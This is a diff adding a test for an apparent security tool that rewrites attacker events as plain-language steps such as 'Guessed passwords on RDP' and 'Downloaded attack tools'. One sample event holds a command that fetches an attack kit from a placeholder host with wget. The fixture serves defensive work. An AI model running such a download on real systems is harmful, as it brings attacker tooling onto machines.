@@ -43,3 +43,14 @@ def test_story_empty():
 def test_failed_lateral_move_is_worded_as_an_attempt():
     steps = attack_story([ev(0, "lateral_movement", "Lateral Movement", to_host="db-prod-01", success="false")])
     assert steps[0]["title"] == "Tried to reach db-prod-01"
+
+
+def test_steps_read_as_plain_language():
+    steps = attack_story([
+        ev(0, "login_failure", "Credential Access", protocol="rdp"),
+        ev(1, "command", "Discovery", command="uname -a"),
+        ev(2, "command", "Persistence", command="crontab -l"),
+        ev(3, "command", "Command and Control", command="wget http://x/kit.sh"),
+    ])
+    assert [s["title"] for s in steps] == [
+        "Guessed passwords on RDP", "Looked around the system", "Set up persistence", "Downloaded attack tools"]
